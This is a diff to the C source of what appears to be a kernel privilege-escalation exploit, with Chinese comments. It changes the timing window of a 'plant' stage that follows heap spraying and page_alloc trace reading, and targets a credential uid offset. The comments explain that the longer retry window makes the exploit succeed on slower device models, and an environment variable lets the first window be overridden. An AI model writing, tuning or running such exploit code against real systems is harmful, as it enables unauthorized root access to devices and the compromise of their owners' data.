@@ -1710,6 +1710,10 @@ static int g_pool_n;
 static int g_rawfd[8] = {-1, -1, -1, -1, -1, -1, -1, -1};
 static _Atomic int g_spray_tids[SPRAY_THREADS];
 
+/* plant 阶段等待 page_alloc 记录的窗口；首轮用 base，重试放宽到 5×（上限 15s）。 */
+static int g_plant_window_ms = 3000;
+static int g_plant_window_base = 3000;
+
 struct spray_arg
 {
     unsigned char *payload;
@@ -2341,7 +2345,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t1 = now_ms();
     int hit = 0, stolen = 0;
 
-    while (!hit && now_ms() - t1 < 3000)
+    /*
+     * 0.96：窗口可调。
+     *
+     * 0.86 把这里从 15s 压到 3s，好处是失败的 plant 很快让位给下一次尝试，
+     * 在快的机器上（1075 条 trace 记录以内就命中）确实更快。但慢一点的机型
+     * （例如 K12x 这类中端，或 DEBUG_LIST 关掉、scan 开销更大的构建）3s 内
+     * 根本读不完 trace，连续 3 次 3s 全空 → 直接判定失败，而 0.85 的 15s
+     * 是能命中的。
+     *
+     * 所以改成：第一次仍用 3s 抢速度，之后每次放宽到 15s 保成功率。
+     * 也可以用 TIMER_PLANT_MS 覆盖首次窗口（调试或特殊机型用）。
+     */
+    while (!hit && now_ms() - t1 < g_plant_window_ms)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
@@ -3146,6 +3162,24 @@ int main(int argc, char **argv)
 
     setvbuf(stdout, NULL, _IONBF, 0);
 
+    /*
+     * 慢机型可以把首轮 plant 窗口调大：TIMER_PLANT_MS=8000。
+     * 默认首轮 3s（快），重试自动放宽到 5 倍（上限 15s）。
+     */
+    {
+        const char *pw = getenv("TIMER_PLANT_MS");
+        if (pw)
+        {
+            int v = atoi(pw);
+            if (v >= 1000 && v <= 60000)
+            {
+                g_plant_window_base = v;
+                g_plant_window_ms = v;
+                logf("[cfg] plant window = %dms\n", v);
+            }
+        }
+    }
+
     /* child re-exec with "wait": block and report, no conf needed */
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify");
@@ -3285,7 +3319,11 @@ int main(int argc, char **argv)
         memset(&r, 0, sizeof(r));
         for (int a = 0; a < 3 && !r.ok; a++)
         {
-            logf("[+] plant attempt %d/3\n", a + 1);
+            /* 首轮抢速度（base，默认 3s），之后放宽到 5 倍（上限 15s）保成功率 */
+            g_plant_window_ms = (a == 0)
+                ? g_plant_window_base
+                : (g_plant_window_base * 5 > 15000 ? 15000 : g_plant_window_base * 5);
+            logf("[+] plant attempt %d/3 (window=%dms)\n", a + 1, g_plant_window_ms);
             run_plant(R + g_cfg.cred_uid_off, 1, 0, &r, raw);
         }
         if (!r.ok)
